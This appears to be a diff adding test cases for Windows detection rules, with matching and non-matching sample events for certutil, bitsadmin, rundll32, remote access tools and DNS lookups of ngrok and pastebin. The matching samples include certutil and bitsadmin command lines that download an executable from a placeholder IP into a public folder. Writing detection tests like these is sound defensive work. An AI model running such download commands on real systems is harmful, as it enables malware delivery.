@@ -1,0 +1,60 @@
+win_proc_certutil_download_or_decode:
+  match:
+    - Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.10/a.exe C:\Users\Public\a.exe'
+    - Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil /decode C:\Users\Public\p.txt C:\Users\Public\p.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil -hashfile C:\Tools\setup.exe SHA256'
+    - Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil -urlcache * delete'
+
+win_proc_bitsadmin_transfer:
+  match:
+    - Image: 'C:\Windows\System32\bitsadmin.exe'
+      OriginalFileName: 'bitsadmin.exe'
+      CommandLine: 'bitsadmin /transfer job /download /priority high http://203.0.113.10/a.exe C:\Users\Public\a.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\bitsadmin.exe'
+      OriginalFileName: 'bitsadmin.exe'
+      CommandLine: 'bitsadmin /list /allusers'
+
+win_net_lolbin_outbound_connection:
+  match:
+    - Initiated: 'true'
+      Image: 'C:\Windows\System32\rundll32.exe'
+      DestinationIp: '203.0.113.77'
+      DestinationPort: 443
+  no_match:
+    - Initiated: 'true'
+      Image: 'C:\Windows\System32\rundll32.exe'
+      DestinationIp: '10.0.0.15'
+      DestinationPort: 445
+    - Initiated: 'true'
+      Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe'
+      DestinationIp: '203.0.113.77'
+      DestinationPort: 443
+
+win_proc_remote_access_tool_execution:
+  match:
+    - Image: 'C:\Users\anna\Downloads\AnyDesk.exe'
+    - Image: 'C:\Program Files\ScreenConnect Client (4f2a)\ScreenConnect.ClientService.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\mstsc.exe'
+
+win_dns_query_tunnel_or_paste_service:
+  match:
+    - Image: 'C:\Users\Public\svc.exe'
+      QueryName: 'a1b2-203-0-113-5.ngrok-free.app'
+    - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      QueryName: 'pastebin.com'
+  no_match:
+    - Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe'
+      QueryName: 'pastebin.com'
+    - Image: 'C:\Windows\System32\svchost.exe'
+      QueryName: 'login.microsoftonline.com'
